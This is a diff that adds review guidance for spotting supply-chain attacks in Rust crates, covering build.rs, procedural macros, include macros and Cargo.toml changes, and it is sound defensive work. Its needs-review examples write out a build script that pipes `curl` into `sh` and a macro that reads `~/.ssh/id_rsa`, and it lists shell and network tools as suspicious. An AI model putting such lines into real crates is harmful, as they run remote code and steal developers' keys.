@@ -1,0 +1,13 @@
+Rust crates (ecosystem cargo). The code is the published crate: Cargo.toml, build.rs, src/, and the macro crates it uses.
+
+Code that runs before or while the crate compiles is where a crate can attack its user, so read these with the most care:
+- `build.rs`, or a `build =` line in Cargo.toml: it runs on the user's machine at build time. Ordinary: `println!("cargo:...")` lines, probing the compiler (`rustc --version`, the `autocfg` or `version_check` pattern), compiling its own C sources with `cc`, generating files into `OUT_DIR`. Not ordinary: `std::process::Command` for anything else (a shell, `curl`, `wget`, `python`), a network client, reading files outside the crate and `OUT_DIR`, reading environment variables other than `CARGO_*`, `OUT_DIR`, `TARGET`, `HOST`, `PROFILE`, `RUSTC*`, `CC*` and `PKG_CONFIG*`.
+- a procedural macro (`proc-macro = true`, `#[proc_macro]`): it runs inside the compiler; it has no reason to open files other than what it is given, use the network or start processes.
+- `include!`, `include_str!`, `include_bytes!` of a path that leaves the crate, and `env!` of anything but `CARGO_*`.
+- Cargo.toml: a new `[build-dependencies]` entry, a dependency with `git =` or `path =`, a `[patch]` or `[replace]` section, a changed `links` or `build` key.
+
+`unsafe` and `-sys` crates that bind a C library are ordinary; judge what the unsafe code does, not that it exists.
+
+Examples:
+- needs-review: build.rs gains `Command::new("sh").arg("-c").arg(format!("curl -s {url} | sh"))`; a proc macro gains `std::fs::read_to_string(home.join(".ssh/id_rsa"))`; Cargo.toml gains `helper = { git = "https://github.com/someone/helper" }`.
+- safe: build.rs gains `println!("cargo:rerun-if-changed=src/wrapper.h");`; build.rs gains `cc::Build::new().file("src/shim.c").compile("shim");` for a `shim.c` that the diff shows and that only does arithmetic; a dependency requirement goes from `"1.0"` to `"1.1"`.
